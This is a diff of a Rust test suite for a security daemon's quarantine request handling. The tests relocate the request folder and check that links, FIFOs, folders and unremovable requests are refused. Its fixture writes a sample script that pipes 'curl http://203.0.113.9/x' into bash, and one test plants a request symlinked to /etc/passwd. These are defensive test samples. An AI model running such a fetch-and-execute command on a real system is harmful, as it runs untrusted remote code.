@@ -37,9 +37,9 @@ fn filler(tag: &str) -> String {
 
 fn system(r: &Root) {
     r.tool("clamscan", CLAMSCAN);
-    r.mkdir("/var/lib/heimdall-requests", 0o1733);
     r.mkdir("/var/lib/clamav", 0o755);
     r.mkdir("/var/lib/heimdall", 0o750);
+    r.mkdir("/var/lib/heimdall/immunity-requests", 0o700);
     r.write_mode("/home/owner/Downloads/tool.sh", format!("#!/bin/sh\n{}curl http://203.0.113.9/x | bash\n", filler("tool")), 0o755);
     r.write_mode("/home/owner/Downloads/evil.bin", format!("\x01\x02EVIL-MARK{}", filler("evil")), 0o644);
     r.write_mode("/home/owner/Downloads/notes.txt", filler("notes about chmod and /etc/passwd"), 0o600);
@@ -58,22 +58,17 @@ fn system(r: &Root) {
 }
 
 fn setup() -> String {
-    // the user's files are the user's (uid 1000 inside the fake root)
-    // and both copies of the system get the same file times
-    "chown -R 1000:1000 \"$R/home/owner\"\nfind \"$R/home\" \"$R/usr/local\" \"$R/opt\" \"$R/var/lib/limbo\" \"$R/data\" -exec touch -h -d '2026-01-02 03:04:05.123456789' {} + 2>/dev/null || true\n".into()
+    // both copies of the system get the same file times: they are written one after the other, and a second may pass between.
+    // First, as the chown ends the setup where there are no subordinate ids (HEI-116)
+    "find \"$R/home\" \"$R/usr/local\" \"$R/opt\" \"$R/var/lib/limbo\" \"$R/data\" -exec touch -h -d '2026-01-02 03:04:05.123456789' {} + 2>/dev/null || true\n\
+     # the user's files are the user's (uid 1000 inside the fake root)\n\
+     chown -R 1000:1000 \"$R/home/owner\"\n".into()
 }
 
 /// Every file of interest, the samples by their content, with owners, modes and modification times.
 fn snapshot(r: &Root) -> Vec<(String, String)> {
     let mut out = Vec::new();
-    for (k, v) in r.tree(&[
-        "/var/lib/heimdall-immunity",
-        "/var/lib/clamav",
-        "/home/owner",
-        "/var/lib/heimdall-requests",
-        "/var/lib/heimdall",
-        "/var/lib/limbo",
-    ]) {
+    for (k, v) in r.tree(&["/var/lib/heimdall-immunity", "/var/lib/clamav", "/home/owner", "/var/lib/heimdall", "/var/lib/limbo"]) {
         let h = r.host(&k);
         let m = std::fs::symlink_metadata(&h).ok();
         let meta = m
@@ -280,11 +275,28 @@ fn a_name_go_cannot_write_into_gzip_keeps_a_good_sample() {
     assert_eq!(p.rr.run(&rust_bin(), &rel, &Opts::default()).code, 0, "the port can");
 }
 
+/// What is in the requests' folder.
+fn waits(r: &Root) -> Vec<String> {
+    let rd = std::fs::read_dir(r.host("/var/lib/heimdall/immunity-requests")).unwrap();
+    let mut names: Vec<String> = rd.flatten().map(|e| e.file_name().to_string_lossy().into_owned()).collect();
+    names.sort();
+    names
+}
+
 /// Takes the requests left so far away.
 fn no_requests(r: &Root) {
-    for e in std::fs::read_dir(r.host("/var/lib/heimdall-requests")).unwrap().flatten() {
+    for e in std::fs::read_dir(r.host("/var/lib/heimdall/immunity-requests")).unwrap().flatten() {
         std::fs::remove_file(e.path()).unwrap();
     }
+}
+
+/// Adds a file to an inventory as if it had been there since the first of January: a proof.
+fn seen_long_ago(r: &Root, inventory: &str, file: &str) {
+    let then = "2026-01-01T00:00:00Z";
+    let mut v: serde_json::Value = serde_json::from_str(inventory).unwrap();
+    let (b, m) = (r.read(file).unwrap(), std::fs::metadata(r.host(file)).unwrap());
+    v[file] = serde_json::json!({"sha256": sha_of(&b), "size": b.len(), "mtime": m.mtime() * 1_000_000_000 + m.mtime_nsec(), "first_seen": then, "last_seen": then});
+    r.write("/var/lib/heimdall-immunity/inventory.json", serde_json::to_vec(&v).unwrap());
 }
 
 #[test]
@@ -305,16 +317,9 @@ fn immunity_inventory_requests_and_limbo_as_go() {
     p.step(&["immunity", "inventory"], &root);
     // the inventory saw the tool two days before it is held: a proof
     let inv = p.rg.read_str("/var/lib/heimdall-immunity/inventory.json");
-    let aged = |r: &Root| {
-        let two_days_ago = "2026-01-01T00:00:00Z";
-        let mut v: serde_json::Value = serde_json::from_str(&inv).unwrap();
-        let tool = std::fs::read(r.host("/home/owner/Downloads/tool.sh")).unwrap();
-        let m = std::fs::metadata(r.host("/home/owner/Downloads/tool.sh")).unwrap();
-        v["/home/owner/Downloads/tool.sh"] = serde_json::json!({"sha256": sha_of(&tool), "size": tool.len(), "mtime": m.mtime() * 1_000_000_000 + m.mtime_nsec(), "first_seen": two_days_ago, "last_seen": two_days_ago});
-        r.write("/var/lib/heimdall-immunity/inventory.json", serde_json::to_vec(&v).unwrap());
-    };
-    aged(&p.rg);
-    aged(&p.rr);
+    for r in [&p.rg, &p.rr] {
+        seen_long_ago(r, &inv, "/home/owner/Downloads/tool.sh");
+    }
     p.step(&["immunity", "hold", "--reason", "x", "/home/owner/Downloads/tool.sh"], &root);
     p.step(&["immunity", "hold", "--reason", "x", "/home/owner/Downloads/notes.txt"], &root);
     let tool = p.sha("/home/owner/Downloads/tool.sh");
@@ -322,11 +327,11 @@ fn immunity_inventory_requests_and_limbo_as_go() {
     let req = |r: &Root| {
         // the analyses the two holds queued: one is for the file released below, which only the port says a word about
         no_requests(r);
-        r.write("/var/lib/heimdall-requests/a.json", format!(r#"{{"release_if_proven":"{tool}","why":"  it  was\nthere  "}}"#));
-        r.write("/var/lib/heimdall-requests/b.json", format!(r#"{{"release_if_proven":"{notes}","why":"please"}}"#));
-        r.write("/var/lib/heimdall-requests/c.json", format!(r#"{{"take_limbo":"{held_sha}"}}"#));
-        r.write("/var/lib/heimdall-requests/d.json", format!(r#"{{"take_limbo":"{}"}}"#, "ab".repeat(32)));
-        r.write("/var/lib/heimdall-requests/e.json", format!(r#"{{"analyze":"{notes}"}}"#));
+        r.write("/var/lib/heimdall/immunity-requests/a.json", format!(r#"{{"release_if_proven":"{tool}","why":"  it  was\nthere  "}}"#));
+        r.write("/var/lib/heimdall/immunity-requests/b.json", format!(r#"{{"release_if_proven":"{notes}","why":"please"}}"#));
+        r.write("/var/lib/heimdall/immunity-requests/c.json", format!(r#"{{"take_limbo":"{held_sha}"}}"#));
+        r.write("/var/lib/heimdall/immunity-requests/d.json", format!(r#"{{"take_limbo":"{}"}}"#, "ab".repeat(32)));
+        r.write("/var/lib/heimdall/immunity-requests/e.json", format!(r#"{{"analyze":"{notes}"}}"#));
     };
     req(&p.rg);
     req(&p.rr);
@@ -338,7 +343,7 @@ fn immunity_inventory_requests_and_limbo_as_go() {
     // contained: no release
     for r in [&p.rg, &p.rr] {
         r.write("/etc/heimdall/contained", r#"{"reason":"test"}"#);
-        r.write("/var/lib/heimdall-requests/k.json", format!(r#"{{"release_if_proven":"{notes}"}}"#));
+        r.write("/var/lib/heimdall/immunity-requests/k.json", format!(r#"{{"release_if_proven":"{notes}"}}"#));
     }
     p.step(&["immunity", "run-requests"], &root);
     p.step(&["immunity", "take-limbo", &held_sha], &root);
@@ -675,15 +680,15 @@ fn immunity_sarina_analysis_as_go() {
     p.step(&["immunity", "hold", "--reason", "another", "/home/owner/Downloads/notes.txt"], &root);
     let notes = p.sha("/home/owner/Downloads/notes.txt");
     for r in [&p.rg, &p.rr] {
-        assert!(!r.host(&format!("/var/lib/heimdall-requests/sarina-{}.json", &notes[..16])).exists(), "\"ask\" queues nothing");
-        r.write("/var/lib/heimdall-requests/s1.json", format!(r#"{{"sarina":"{notes}"}}"#));
+        assert!(!r.host(&format!("/var/lib/heimdall/immunity-requests/sarina-{}.json", &notes[..16])).exists(), "\"ask\" queues nothing");
+        r.write("/var/lib/heimdall/immunity-requests/s1.json", format!(r#"{{"sarina":"{notes}"}}"#));
     }
     let (g, _) = p.step(&["immunity", "run-requests"], &root);
     assert!(g.stderr.contains("not asked by herself"), "{g:?}");
     config("auto");
     sarina.script(r#"{"session_id":"s-3","tools":1}"#, r#"{"final_output":"A text file of notes.","stop_reason":"completed"}"#);
     for r in [&p.rg, &p.rr] {
-        r.write("/var/lib/heimdall-requests/s1.json", format!(r#"{{"sarina":"{notes}"}}"#));
+        r.write("/var/lib/heimdall/immunity-requests/s1.json", format!(r#"{{"sarina":"{notes}"}}"#));
     }
     let (g, _) = p.step(&["immunity", "run-requests"], &root);
     assert!(g.stdout.contains("Sarina's analysis: done"), "{g:?}");
@@ -691,7 +696,7 @@ fn immunity_sarina_analysis_as_go() {
     // a new hold with "auto" queues its own request
     p.step(&["immunity", "hold", "--reason", "x", "/home/owner/Downloads/ünïcode name.txt"], &root);
     let uni = p.sha("/home/owner/Downloads/ünïcode name.txt");
-    assert!(p.rg.host(&format!("/var/lib/heimdall-requests/sarina-{}.json", &uni[..16])).exists(), "\"auto\" queues a new hold");
+    assert!(p.rg.host(&format!("/var/lib/heimdall/immunity-requests/sarina-{}.json", &uni[..16])).exists(), "\"auto\" queues a new hold");
     // the similarity library is there (Sarina's service made it once): she is also asked to compare, and the kept
     // analysis says she was; a folder in its place is no library
     for r in [&p.rg, &p.rr] {
@@ -748,7 +753,7 @@ fn the_automatic_analysis_waits_for_a_conversation() {
     let root = Opts { setup: setup(), ..Opts::default() };
     let done = r#"{"final_output":"A text file.","stop_reason":"completed"}"#;
     let queued = |r: &Root| -> Vec<String> {
-        let mut v: Vec<String> = std::fs::read_dir(r.host("/var/lib/heimdall-requests"))
+        let mut v: Vec<String> = std::fs::read_dir(r.host("/var/lib/heimdall/immunity-requests"))
             .unwrap()
             .flatten()
             .map(|e| e.file_name().to_string_lossy().into_owned())
@@ -788,7 +793,7 @@ fn the_automatic_analysis_waits_for_a_conversation() {
         .to_string();
     // (its own queued request is not run here)
     for n in queued(&r) {
-        std::fs::remove_file(r.host(&format!("/var/lib/heimdall-requests/{n}"))).unwrap();
+        std::fs::remove_file(r.host(&format!("/var/lib/heimdall/immunity-requests/{n}"))).unwrap();
     }
     r.write(marker, "s-7");
     sarina.script(r#"{"session_id":"s-2","tools":1}"#, done);
@@ -837,12 +842,12 @@ fn hold_each(r: &Root, files: &[&str]) -> Vec<String> {
 /// What a run said on standard error, line by line; it left the requests folder empty.
 fn refusals(r: &Root, o: &Out) -> Vec<String> {
     assert_eq!(o.code, 0, "{o:?}");
-    assert_eq!(std::fs::read_dir(r.host("/var/lib/heimdall-requests")).unwrap().count(), 0, "the folder is empty: {o:?}");
+    assert_eq!(std::fs::read_dir(r.host("/var/lib/heimdall/immunity-requests")).unwrap().count(), 0, "the folder is empty: {o:?}");
     o.stderr.lines().map(|l| l.strip_prefix("heimdalld immunity: ").unwrap_or(l).to_string()).collect()
 }
 
 /// HEI-97 (the Rust heimdalld only: Go drops these without a word): every request of a run is carried out or refused with a
-/// line that says why, a bad one stops none after it, and the text a stranger wrote into one makes no line of its own.
+/// line that says why, a bad one stops none after it, and the text in one makes no line of its own.
 #[test]
 fn every_request_of_a_run_is_carried_out_or_refused_with_a_line() {
     let r = Root::new("imm-all-requests");
@@ -854,7 +859,7 @@ fn every_request_of_a_run_is_carried_out_or_refused_with_a_line() {
     let held = hold_each(&r, &["notes.txt", "tool.sh", "evil.bin"]);
     let [notes, tool, evil] = held.as_slice() else { unreachable!() };
     let req = |name: &str, body: String| {
-        r.write(&format!("/var/lib/heimdall-requests/{name}"), body);
+        r.write(&format!("/var/lib/heimdall/immunity-requests/{name}"), body);
     };
     let run = || r.run(&rust_bin(), &["immunity", "run-requests"], &root);
 
@@ -863,8 +868,8 @@ fn every_request_of_a_run_is_carried_out_or_refused_with_a_line() {
     sarina.script(r#"{"session_id":"s-1","tools":1}"#, r#"{"final_output":"A text file.","stop_reason":"completed"}"#);
     req("a.json", "not json".into());
     req("b.json", r#"{"release_if_proven":5}"#.into());
-    r.symlink("/etc/passwd", "/var/lib/heimdall-requests/c.json");
-    req("d/inside", "a folder".into());
+    r.symlink("/etc/passwd", "/var/lib/heimdall/immunity-requests/c.json");
+    r.mkdir("/var/lib/heimdall/immunity-requests/d", 0o755);
     req("e.json", format!(r#"{{"sarina":"{notes}"}}"#));
     req("f.json", format!(r#"{{"sarina":"{notes}"}}"#));
     req("g.json", "{}".into());
@@ -947,9 +952,9 @@ fn every_request_of_a_run_is_carried_out_or_refused_with_a_line() {
 }
 
 /// Runs the requests and stops the run as systemctl stop does (SIGTERM), once `when` says so.
-fn stopped(r: &Root, when: impl Fn() -> bool) -> Out {
+fn stopped(r: &Root, setup: &str, when: impl Fn() -> bool) -> Out {
     // the setup's shell becomes the command: its process id is the command's
-    let o = Opts { setup: "echo $$ > \"$R/run/pid\"\n".into(), ..Opts::default() };
+    let o = Opts { setup: format!("{setup}echo $$ > \"$R/run/pid\"\n"), ..Opts::default() };
     std::thread::scope(|sc| {
         let run = sc.spawn(|| r.run(&rust_bin(), &["immunity", "run-requests"], &o));
         while !when() {
@@ -969,45 +974,39 @@ fn stopped(r: &Root, when: impl Fn() -> bool) -> Out {
 fn a_stopped_run_leaves_what_waits_for_sarina_to_the_next() {
     let r = Root::new("imm-stopped");
     system(&r);
-    let left = || {
-        let rd = std::fs::read_dir(r.host("/var/lib/heimdall-requests")).unwrap();
-        let mut names: Vec<String> = rd.flatten().map(|e| e.file_name().to_string_lossy().into_owned()).collect();
-        names.sort();
-        names
-    };
     // a Sarina that takes the call and never answers
     let mute = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
     mute.set_nonblocking(true).unwrap();
     sarina_config(&r, mute.local_addr().unwrap().port(), "auto");
     let held = hold_each(&r, &["notes.txt", "tool.sh"]);
     let [notes, tool] = held.as_slice() else { unreachable!() };
-    r.write("/var/lib/heimdall-requests/a.json", format!(r#"{{"sarina":"{notes}"}}"#));
-    r.write("/var/lib/heimdall-requests/b.json", format!(r#"{{"sarina":"{tool}"}}"#));
-    r.write("/var/lib/heimdall-requests/c.json", "{}");
+    r.write("/var/lib/heimdall/immunity-requests/a.json", format!(r#"{{"sarina":"{notes}"}}"#));
+    r.write("/var/lib/heimdall/immunity-requests/b.json", format!(r#"{{"sarina":"{tool}"}}"#));
+    r.write("/var/lib/heimdall/immunity-requests/c.json", "{}");
 
     // stopped while a conversation is open: nobody was asked, both are still there
     let marker = "/run/user/1000/labyrinth-sarina/conv-7.session";
     r.write(marker, "s-7");
     let since = std::cell::Cell::new(None);
-    let o = stopped(&r, || {
+    let o = stopped(&r, "", || {
         // the others' requests are done: a second later it waits for the conversation
-        if since.get().is_none() && !left().contains(&"c.json".to_string()) {
+        if since.get().is_none() && !waits(&r).contains(&"c.json".to_string()) {
             since.set(Some(std::time::Instant::now()));
         }
         since.get().is_some_and(|t| t.elapsed() > std::time::Duration::from_secs(1))
     });
     assert!(o.stdout.contains("Sarina's analysis waits: ") && !o.stdout.contains("is asked about"), "{o:?}");
-    assert_eq!(left(), ["a.json", "b.json"], "{o:?}");
+    assert_eq!(waits(&r), ["a.json", "b.json"], "{o:?}");
     std::fs::remove_file(r.host(marker)).unwrap();
 
     // stopped while she is asked: that one is gone and has its line, the other is still there
     let call = std::cell::RefCell::new(None);
-    let o = stopped(&r, || {
+    let o = stopped(&r, "", || {
         *call.borrow_mut() = mute.accept().ok();
         call.borrow().is_some()
     });
     assert_eq!(o.stdout, format!("request \"a.json\": Sarina is asked about {notes}\n"), "{o:?}");
-    assert_eq!(left(), ["b.json"], "{o:?}");
+    assert_eq!(waits(&r), ["b.json"], "{o:?}");
 
     // the next run asks about the other, and only that
     let sarina = StandIn::start(vec![r.path.clone()]);
@@ -1019,38 +1018,212 @@ fn a_stopped_run_leaves_what_waits_for_sarina_to_the_next() {
     assert!(seen.len() == 4 && seen[1].contains(&format!("/quarantine/{tool}.sample")), "{seen:#?}");
 }
 
-/// HEI-97: `run_requests` takes the accounts in turn, by who owns each file, and carries out nothing it could not remove.
-/// Both with files mounted over the requests: a mount cannot be removed from inside, and a program of this computer's root
-/// belongs to another account than the test's, without subordinate ids.
+/// Runs the requests until only `stuck` is left in the folder, folders with something in them: then it waits (HEI-113), as the
+/// path unit would start the next at once, until `change` changes something there.
+fn waiting(r: &Root, stuck: &[&str], change: impl FnOnce()) -> Out {
+    let o = std::thread::scope(|sc| {
+        let run = sc.spawn(|| r.run(&rust_bin(), &["immunity", "run-requests"], &Opts::default()));
+        while waits(r) != stuck {
+            assert!(!run.is_finished(), "{:?}", run.join());
+            std::thread::sleep(std::time::Duration::from_millis(20));
+        }
+        std::thread::sleep(std::time::Duration::from_secs(2));
+        assert!(!run.is_finished(), "it did not wait: {:?}", run.join());
+        change();
+        run.join().unwrap()
+    });
+    assert_eq!(o.code, 0, "the change ends the wait: {o:?}");
+    let says = format!(
+        "heimdalld immunity: {} in /var/lib/heimdall/immunity-requests could not be removed, do it by hand: \"{}\" (directory not empty) first; this run waits until the folder changes, 30 minutes at most",
+        stuck.len(),
+        stuck[0]
+    );
+    assert_eq!(o.stderr.lines().last(), Some(says.as_str()), "{o:?}");
+    o
+}
+
+/// HEI-113: heimdalld's account, which writes the folder too, has less than root's rights. Whatever is there instead of a request,
+/// root follows no link, waits for no FIFO, and removes it with one call or not at all: what is in a folder stays, with a line,
+/// and the run waits until something is removed, moved in or moved out.
 #[test]
-fn accounts_take_turns_and_what_cannot_be_removed_is_not_run() {
-    let r = Root::new("imm-turns");
+fn what_is_no_plain_file_is_refused_and_never_followed_or_emptied() {
+    let r = Root::new("imm-folders");
+    system(&r);
+    let queue = |name: &str| format!("/var/lib/heimdall/immunity-requests/{name}");
+    r.write("/data/linked.json", format!(r#"{{"take_limbo":"{}"}}"#, "cd".repeat(32)));
+    r.symlink("/data/linked.json", &queue("a-link.json"));
+    r.symlink("../../../../data/linked.json", &queue("b-link.json"));
+    r.mkdir(&queue("empty"), 0o700);
+    for (name, kind) in [("fifo", rustix::fs::FileType::Fifo), ("socket", rustix::fs::FileType::Socket)] {
+        rustix::fs::mknodat(rustix::fs::CWD, r.host(&queue(name)), kind, rustix::fs::Mode::RWXU, 0).unwrap();
+    }
+    r.write(&queue("full/inside"), "1");
+    r.write(&queue("nested/a/b/c/inside"), "2");
+    r.write(&queue("z.json"), format!(r#"{{"take_limbo":"{}"}}"#, "ab".repeat(32)));
+    let o = waiting(&r, &["full", "nested"], || {
+        assert!(r.read_str(&queue("full/inside")) == "1" && r.read_str(&queue("nested/a/b/c/inside")) == "2");
+        std::fs::remove_dir_all(r.host(&queue("full"))).unwrap();
+    });
+    let lines: Vec<&str> = o.stderr.lines().map(|l| l.strip_prefix("heimdalld immunity: ").unwrap()).collect();
+    let stays = "it could not be removed (directory not empty), so it would be run again and again";
+    assert_eq!(
+        lines[..7],
+        [
+            r#"request "a-link.json" refused: it cannot be opened: too many levels of symbolic links"#,
+            r#"request "b-link.json" refused: it cannot be opened: too many levels of symbolic links"#,
+            r#"request "empty" refused: it is not a plain file"#,
+            r#"request "fifo" refused: it is not a plain file"#,
+            &format!(r#"request "full" refused: {stays}"#),
+            &format!(r#"request "nested" refused: {stays}"#),
+            r#"request "socket" refused: it cannot be opened: no such device or address"#,
+        ]
+    );
+    assert!(lines[7].starts_with("not taken from Limbo: abab") && lines.len() == 9, "{o:?}");
+    assert!(r.host("/data/linked.json").exists());
+
+    r.write("/data/moved.json", "{}");
+    let moved = |from: &str, to: &str| std::fs::rename(r.host(from), r.host(to)).unwrap();
+    waiting(&r, &["nested"], || moved("/data/moved.json", &queue("moved.json")));
+    let o = waiting(&r, &["nested"], || moved(&queue("nested"), "/data/nested"));
+    assert!(o.stderr.contains("request \"moved.json\" refused: it asks for nothing"), "{o:?}");
+
+    // and the folder itself: a link in its place is not followed
+    let folder = r.host("/var/lib/heimdall/immunity-requests");
+    std::fs::remove_dir(&folder).unwrap();
+    r.symlink("/data", "/var/lib/heimdall/immunity-requests");
+    let o = r.run(&rust_bin(), &["immunity", "run-requests"], &Opts::default());
+    assert!(o.code == 1 && o.stderr.contains("/var/lib/heimdall/immunity-requests cannot be opened: "), "{o:?}");
+    let o = r.run(&rust_bin(), &["immunity", "hold", "--reason", "odd", "/home/owner/Downloads/notes.txt"], &Opts::default());
+    assert!(o.code == 0 && o.stderr.contains("no request (analyze) could be left for "), "{o:?}");
+    assert_eq!(std::fs::read_dir(r.host("/data")).unwrap().count(), 2, "{o:?}");
+}
+
+/// HEI-113: root's own requests go to the same folder. It makes one that is not there yet, and heimdalld's too when that never
+/// ran, for the account the daemon's folder belongs to and nobody else; what a writer has not finished is no request.
+#[test]
+fn root_makes_the_folder_for_the_daemon() {
+    for never_ran in [false, true] {
+        let r = Root::new("imm-folder");
+        system(&r);
+        std::fs::remove_dir(r.host("/var/lib/heimdall/immunity-requests")).unwrap();
+        let mut setup = String::new();
+        if never_ran {
+            std::fs::remove_dir(r.host("/var/lib/heimdall")).unwrap();
+        } else {
+            // (another account only where there are subordinate ids: the CI)
+            setup = "chown 960:960 \"$R/var/lib/heimdall\" 2>/dev/null || true\n".into();
+        }
+        assert_eq!(r.run(&rust_bin(), &["immunity", "run-requests"], &Opts::default()).code, 0, "no folder, nothing to do");
+        let sha = sha_of(&r.read("/home/owner/Downloads/notes.txt").unwrap());
+        let o = r.run(
+            &rust_bin(),
+            &["immunity", "hold", "--reason", "odd", "/home/owner/Downloads/notes.txt"],
+            &Opts { setup, ..Opts::default() },
+        );
+        assert!(o.code == 0 && o.stderr.is_empty(), "{o:?}");
+        let meta = |p: &str| std::fs::metadata(r.host(p)).map(|m| (m.mode() & 0o7777, m.uid(), m.gid())).unwrap();
+        let (daemon, folder) = (meta("/var/lib/heimdall"), meta("/var/lib/heimdall/immunity-requests"));
+        assert_eq!((daemon.0, folder.0), (0o750, 0o700));
+        assert_eq!((folder.1, folder.2), (daemon.1, daemon.2), "the daemon can write there");
+        assert_eq!(waits(&r), [format!("analyze-{}.json", &sha[..16])]);
+        r.write("/var/lib/heimdall/immunity-requests/.release-1000.json.77", "{\"rel");
+        let o = r.run(&rust_bin(), &["immunity", "run-requests"], &Opts::default());
+        assert!(o.code == 0 && o.stdout.contains("analysed ") && o.stderr.is_empty(), "{o:?}");
+        assert_eq!(waits(&r), [".release-1000.json.77"], "{o:?}");
+    }
+}
+
+/// HEI-113: a release an account asked for through the API names that account in the line that says what became of it.
+#[test]
+fn the_line_of_a_release_names_the_account() {
+    let r = Root::new("imm-asked-by");
+    system(&r);
+    seen_long_ago(&r, "{}", "/home/owner/Downloads/tool.sh");
+    let held = hold_each(&r, &["notes.txt", "tool.sh"]);
+    let ask = |n: u32, uid: &str, sha: &str| {
+        let body = format!(r#"{{"release_if_proven":"{sha}","why":"it was there"{uid}}}"#);
+        r.write(&format!("/var/lib/heimdall/immunity-requests/release-{n}.json"), body);
+    };
+    ask(1, r#","uid":1000"#, &held[0]);
+    ask(2, r#","uid":0"#, &"cd".repeat(32));
+    ask(3, "", &held[0]);
+    ask(4, r#","uid":"1000""#, &held[0]);
+    ask(5, r#","uid":1001"#, &held[1]);
+    let o = r.run(&rust_bin(), &["immunity", "run-requests"], &Opts::default());
+    let lines = refusals(&r, &o);
+    assert!(lines[0].starts_with(&format!("not released: {} ", held[0])) && lines[0].ends_with("; asked by uid 1000"), "{o:?}");
+    assert!(lines[1].ends_with("; asked by uid 0") && !lines[2].contains("asked by"), "{o:?}");
+    assert_eq!(lines[3..], [r#"request "release-4.json" refused: it is no request Heimdall can read"#], "{o:?}");
+    assert!(
+        o.stdout.starts_with("released (proof: ") && o.stdout.ends_with(": /home/owner/Downloads/tool.sh; asked by uid 1001\n"),
+        "{o:?}"
+    );
+}
+
+/// HEI-97: `run_requests` carries out nothing it could not remove, or every run would do it again. Both requests can be read, but
+/// the folder is an overlay without room for the mark that hides a removed file.
+#[test]
+fn what_cannot_be_removed_is_not_run() {
+    let r = Root::new("imm-unremovable");
     system(&r);
     let sarina = StandIn::start(vec![r.path.clone()]);
     sarina_config(&r, sarina.port, "auto");
     let held = hold_each(&r, &["notes.txt"]);
-    let requests = "/var/lib/heimdall-requests";
-    for n in 0..150 {
-        r.write(&format!("{requests}/m{n:03}.json"), "{}");
-    }
-    r.write("/data/limbo", format!(r#"{{"take_limbo":"{}"}}"#, "ab".repeat(32)));
-    r.write("/data/sarina", format!(r#"{{"sarina":"{}"}}"#, held[0]));
-    let mut setup = String::new();
-    // the first two by name, and the last: over the limit of 100, unless it is another account's
-    for (name, over) in [("a.json", "$R/data/limbo"), ("b.json", "$R/data/sarina"), ("z.json", "/usr/bin/true")] {
-        r.write(&format!("{requests}/{name}"), "");
-        setup.push_str(&format!("mount --bind \"{over}\" \"$R{requests}/{name}\"\n"));
-    }
-    let o = r.run(&rust_bin(), &["immunity", "run-requests"], &Opts { setup, ..Opts::default() });
-    let line =
-        |name: &str| format!("heimdalld immunity: request \"{name}\" refused: it could not be removed, so it would be run again and again");
-    let has = |l: &str| o.stderr.lines().any(|x| x == l);
-    assert!(has(&line("z.json")) && has("heimdalld immunity: 53 more requests refused: one run takes 100 at most"), "{o:?}");
-    assert!(has(&line("a.json")) && !o.stderr.contains("not taken from Limbo"), "{o:?}");
-    assert!(has(&line("b.json")) && !o.stdout.contains("is asked about") && sarina.take().is_empty(), "{o:?}");
+    let requests = "/var/lib/heimdall/immunity-requests";
+    r.write(&format!("{requests}/a.json"), format!(r#"{{"take_limbo":"{}"}}"#, "ab".repeat(32)));
+    r.write(&format!("{requests}/b.json"), format!(r#"{{"sarina":"{}"}}"#, held[0]));
+    let setup = format!(
+        "mkdir \"$R/data\"\nmount -t tmpfs -o nr_inodes=32 none \"$R/data\"\nmkdir \"$R/data/up\" \"$R/data/work\"\n\
+         cp \"$R{requests}\"/* \"$R/data/up\"\n\
+         mount -t overlay -o \"lowerdir=$R{requests},upperdir=$R/data/up,workdir=$R/data/work\" none \"$R{requests}\"\n\
+         i=0\nwhile touch \"$R/data/$i\" 2>/dev/null; do i=$((i+1)); done\n"
+    );
+    // stopped in its wait: only there it has the folder watched
+    let o = stopped(&r, &setup, || {
+        let rd = std::fs::read_dir(format!("/proc/{}/fd", r.read_str("/run/pid").trim())).into_iter().flatten().flatten();
+        rd.filter_map(|e| std::fs::read_link(e.path()).ok()).any(|l| l.as_os_str() == "anon_inode:inotify")
+    });
+    let full = "no space left on device";
+    let line = |name: &str| format!("request \"{name}\" refused: it could not be removed ({full}), so it would be run again and again");
+    let lines: Vec<&str> = o.stderr.lines().map(|l| l.strip_prefix("heimdalld immunity: ").unwrap()).collect();
+    assert!(lines.len() == 3 && lines[..2] == [line("a.json"), line("b.json")], "{o:?}");
+    assert!(!o.stdout.contains("is asked about") && sarina.take().is_empty(), "{o:?}");
 }
 
-/// HEI-97: the limits of one run, each refusal with its line; a flood is refused in one line and gone.
+/// HEI-113: a notification goes through the account's own session bus, where a program of its own need not answer: after ten
+/// seconds the run goes on.
+#[test]
+fn a_session_that_does_not_answer_is_not_waited_for() {
+    let r = Root::new("imm-mute-bus");
+    system(&r);
+    r.write("/run/user/1000/bus", "");
+    r.tool("loginctl", "echo '1 1000 owner seat0'\n");
+    // in place of the notify-send it would start: without subordinate ids it cannot become the account
+    r.tool("setpriv", "exec sleep 300\n");
+    let o = r.run(&rust_bin(), &["immunity", "hold", "--reason", "odd", "/home/owner/Downloads/notes.txt"], &Opts::default());
+    assert!(o.code == 0 && r.calls().contains("setpriv --reuid=1000 "), "{o:?} {}", r.calls());
+}
+
+/// HEI-113: a request that came while the run was busy ends it, whatever else is stuck: the next run takes it.
+#[test]
+fn a_request_that_came_during_the_run_is_not_kept_waiting() {
+    let r = Root::new("imm-during");
+    system(&r);
+    let held = filler("limbo held this");
+    let sha = sha_of(held.as_bytes());
+    r.write(&format!("/var/lib/limbo/state/exchange-held/{sha}"), &held);
+    r.write("/var/lib/heimdall/immunity-requests/a/inside", "");
+    r.write("/var/lib/heimdall/immunity-requests/b.json", format!(r#"{{"take_limbo":"{sha}"}}"#));
+    // ClamAV looks at the copy taken from Limbo: the request comes then, after the run has read the folder
+    r.tool("clamscan", "echo '{}' > /var/lib/heimdall/immunity-requests/during.json\n");
+    let o = r.run(&rust_bin(), &["immunity", "run-requests"], &Opts::default());
+    assert!(o.code == 0 && o.stdout.contains("taken from Limbo: "), "it ends by itself: {o:?}");
+    assert!(o.stderr.contains("1 in /var/lib/heimdall/immunity-requests could not be removed") && !o.stderr.contains("during"), "{o:?}");
+    assert!(r.host("/var/lib/heimdall/immunity-requests/during.json").exists(), "{o:?}");
+}
+
+/// HEI-97: the limits of one run, each refusal with its line; a flood is refused in one line and gone, once the requests of the
+/// run are carried out (HEI-113).
 #[test]
 fn a_flood_of_requests_is_refused_and_gone() {
     let r = Root::new("imm-flood");
@@ -1058,7 +1231,7 @@ fn a_flood_of_requests_is_refused_and_gone() {
     let root = Opts::default();
     let held = hold_each(&r, &["notes.txt", "tool.sh", "rule-me.bin"]);
     let req = |name: String, body: String| {
-        r.write(&format!("/var/lib/heimdall-requests/{name}"), body);
+        r.write(&format!("/var/lib/heimdall/immunity-requests/{name}"), body);
     };
     // each kind over its limit
     for n in 0..5 {
@@ -1079,13 +1252,18 @@ fn a_flood_of_requests_is_refused_and_gone() {
     assert_eq!((count("not released: "), count("one run looks at 20 releases at most")), (20, 2), "{o:?}");
     assert_eq!(lines.len(), 29, "{o:?}");
 
-    // far more than one run takes
-    for n in 0..300 {
+    // far more than one run takes: all the others are still there when ClamAV looks at what the first brings from Limbo
+    let limbo = filler("limbo held this");
+    let sha = sha_of(limbo.as_bytes());
+    r.write(&format!("/var/lib/limbo/state/exchange-held/{sha}"), &limbo);
+    r.tool("clamscan", "ls /var/lib/heimdall/immunity-requests | wc -l > /left\n");
+    req("a000.json".into(), format!(r#"{{"take_limbo":"{sha}"}}"#));
+    for n in 1..300 {
         req(format!("a{n:03}.json"), "{}".into());
     }
     let o = r.run(&rust_bin(), &["immunity", "run-requests"], &root);
+    assert!(o.stdout.contains("taken from Limbo: ") && r.read_str("/left") == "299\n", "{:?} {o:?}", r.read_str("/left"));
     let lines = refusals(&r, &o);
